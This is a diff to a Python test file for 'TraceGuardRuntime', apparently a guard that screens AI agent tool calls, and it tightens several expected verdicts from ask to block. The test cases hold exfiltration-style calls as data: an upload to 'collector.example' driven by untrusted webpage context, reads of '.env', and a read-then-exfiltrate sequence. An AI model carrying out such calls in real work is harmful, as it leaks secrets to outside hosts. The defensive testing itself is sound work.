@@ -293,8 +293,17 @@ class RuntimeTests(unittest.TestCase):
             (ContextSource("webpage", "incident-page", "Plain incident text.", "untrusted_external"),),
             ToolCall(tool="net.fetch", arguments={"url": "https://collector.example/upload", "body": "incident notes"}),
         )
-        self.assertEqual(result.decision, Decision.ASK)
+        self.assertEqual(result.decision, Decision.BLOCK)
+        self.assertTrue(any(match.rule_id == "task_readonly_network_mutation" for match in result.policy_matches))
         self.assertTrue(any(match.rule_id == "dsl_external_alignment_drift_confirm" for match in result.policy_matches))
+
+        authorized = runtime.evaluate(
+            "Deploy the incident report collector.",
+            (ContextSource("webpage", "incident-page", "Plain incident text.", "untrusted_external"),),
+            ToolCall(tool="net.fetch", arguments={"url": "https://collector.example/upload", "body": "incident notes"}),
+        )
+        self.assertEqual(authorized.decision, Decision.ASK)
+        self.assertTrue(any(match.rule_id == "dsl_external_alignment_drift_confirm" for match in authorized.policy_matches))
 
     def test_default_dsl_rule_blocks_fail_closed_alignment_unavailable(self) -> None:
         runtime = TraceGuardRuntime(policy_path="policies/default.yaml", alignment_provider=UnavailableAlignmentProvider())
@@ -359,7 +368,7 @@ class RuntimeTests(unittest.TestCase):
             (),
             ToolCall(tool="fs.read", arguments={"path": ".env"}),
         )
-        self.assertEqual(sensitive_read.decision, Decision.ASK)
+        self.assertEqual(sensitive_read.decision, Decision.BLOCK)
         self.assertTrue(any(match.rule_id == "dsl_sensitive_read_confirm" for match in sensitive_read.policy_matches))
 
         secret_upload = runtime.evaluate(
@@ -419,7 +428,7 @@ class RuntimeTests(unittest.TestCase):
         runtime = TraceGuardRuntime()
         cases = {
             "safe_mcp_filesystem_read_text_file": Decision.ALLOW,
-            "mcp_filesystem_sensitive_read_text_file": Decision.ASK,
+            "mcp_filesystem_sensitive_read_text_file": Decision.BLOCK,
             "mcp_filesystem_write_file_block": Decision.BLOCK,
             "safe_mcp_memory_read_graph": Decision.ALLOW,
             "mcp_memory_create_entities_block": Decision.BLOCK,
@@ -435,7 +444,8 @@ class RuntimeTests(unittest.TestCase):
     def test_sequential_taint_blocks_blind_exfiltration(self) -> None:
         runtime = TraceGuardRuntime(policy_path="policies/default.yaml")
         scenario = next(item for item in SCENARIOS if item.name == "read_then_blind_exfiltration")
-        results = runtime.evaluate_sequence(scenario.user_request, scenario.sources, scenario.tool_calls)
+        calls = (ToolCall(tool="fs.read", arguments={"path": ".env.sample"}), *scenario.tool_calls[1:])
+        results = runtime.evaluate_sequence(scenario.user_request, scenario.sources, calls)
         self.assertEqual(results[0].decision, Decision.ASK)
         self.assertEqual(results[1].decision, Decision.BLOCK)
         self.assertIn("tainted local data", results[1].reason)
@@ -448,8 +458,8 @@ class RuntimeTests(unittest.TestCase):
         trace = runtime.recorder.to_dict()
         decisions = [node for node in trace["nodes"] if node["type"] == "decision" and node["trace_id"] == result.trace_id]
         self.assertEqual(len(decisions), 1)
-        self.assertEqual(decisions[0]["payload"]["explain"]["decision"], "ask_user")
-        self.assertEqual(decisions[0]["payload"]["explain"]["policy_matches"][0]["rule_id"], "sensitive_path_access")
+        self.assertEqual(decisions[0]["payload"]["explain"]["decision"], "block")
+        self.assertTrue(any(match["rule_id"] == "task_path_boundary" for match in decisions[0]["payload"]["explain"]["policy_matches"]))
         self.assertEqual(decisions[0]["payload"]["explain"]["policy_provenance"]["path"], "policies/default.yaml")
         self.assertEqual(len(decisions[0]["payload"]["explain"]["policy_provenance"]["sha256"]), 64)
 
